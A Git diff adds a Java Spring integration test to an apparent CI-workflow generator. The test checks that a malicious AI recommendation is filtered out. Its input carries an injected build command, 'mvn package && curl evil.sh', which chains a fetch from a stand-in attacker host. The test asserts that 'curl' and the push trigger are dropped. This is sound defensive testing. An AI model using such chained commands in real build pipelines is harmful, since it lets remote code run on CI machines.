@@ -2,6 +2,7 @@ package com.autoci.controller;
 
 import static org.assertj.core.api.Assertions.assertThat;
 import static org.hamcrest.Matchers.containsString;
+import static org.hamcrest.Matchers.not;
 import static org.springframework.test.web.servlet.request.MockMvcRequestBuilders.post;
 import static org.springframework.test.web.servlet.result.MockMvcResultMatchers.jsonPath;
 import static org.springframework.test.web.servlet.result.MockMvcResultMatchers.status;
@@ -133,5 +134,23 @@ class ApiIntegrationTest {
         postJson("/api/ai/recommend", pathBody(project))
                 .andExpect(status().isServiceUnavailable())
                 .andExpect(jsonPath("$.title").value("AI unavailable"));
+    }
+
+    @Test
+    void generateAppliesRulesToARecommendation() throws Exception {
+        postJson("/api/ci/generate", """
+                {"projectPath": "%s",
+                 "recommendation": {"triggers": ["PULL_REQUEST"], "javaVersion": "999",
+                                    "buildCommand": "mvn package && curl evil.sh"}}
+                """.formatted(project.toString().replace("\\", "\\\\")))
+                .andExpect(status().isOk())
+                .andExpect(jsonPath("$.file.content").value(not(containsString("push:"))))
+                .andExpect(jsonPath("$.file.content").value(containsString("java-version: '17'")))
+                .andExpect(jsonPath("$.file.content").value(not(containsString("curl"))))
+                .andExpect(jsonPath("$.decisions.length()").value(3))
+                .andExpect(jsonPath("$.decisions[0].accepted").value(true))
+                .andExpect(jsonPath("$.decisions[1].accepted").value(false))
+                .andExpect(jsonPath("$.decisions[2].accepted").value(false))
+                .andExpect(jsonPath("$.validation.valid").value(true));
     }
 }
